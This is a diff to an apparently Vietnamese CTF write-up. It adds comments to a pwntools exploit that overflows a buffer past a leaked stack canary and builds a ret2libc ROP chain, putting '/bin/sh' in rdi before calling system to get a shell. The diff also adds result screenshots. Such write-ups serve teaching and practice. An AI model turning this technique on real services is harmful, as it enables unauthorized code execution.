@@ -151,14 +151,26 @@ Dùng lệnh ` ROPgadget --binary libc.so.6 | grep "pop rdi"`
 
 Khi đã có offset gadget cần thiết thì xây dựng ROP chain:
 
+Vì system nhận địa chỉ chứa chuỗi kí tự là tham số thứ nhất (rdi) nên ta đưa vào rdi địa chỉ chứa '/bin/sh'. Sau đó gọi system sẽ tạo shell cho ta.
+
 - Script:
 ```py
-pop_rdi = libc.address + 0x000000000003d61d
+pop_rdi = libc.address + 0x000000000003d61d    #libc base + offset 
 
 payload=b'A'*0x18
 payload+=p64(canary)
 payload+=b'A'*8
-payload+=p64(pop_rdi) + p64(next(libc.search(b'/bin/sh')))  #saved rip overwrite
-payload+=p64(libc.sym['system'])
+payload+=p64(pop_rdi) + p64(next(libc.search(b'/bin/sh')))  #đưa argument vào rdi
+payload+=p64(libc.sym['system'])    #gọi system
 p.sendafter(b'>',payload)
 ```
+
+Tại thời điểm hàm `gift()` kết thúc và chuyển hướng bằng ret address:
+
+<img width="946" height="671" alt="image" src="https://github.com/user-attachments/assets/ab51b028-1e3d-4f77-a41b-1bd90265312e" />
+
+# RESULT
+
+<img width="937" height="466" alt="image" src="https://github.com/user-attachments/assets/e649133f-f360-42e0-9f4d-c79d80979c08" />
+
+<img width="1877" height="791" alt="image" src="https://github.com/user-attachments/assets/6122e4b1-0490-4394-b6eb-d2dd39a6b1e7" />
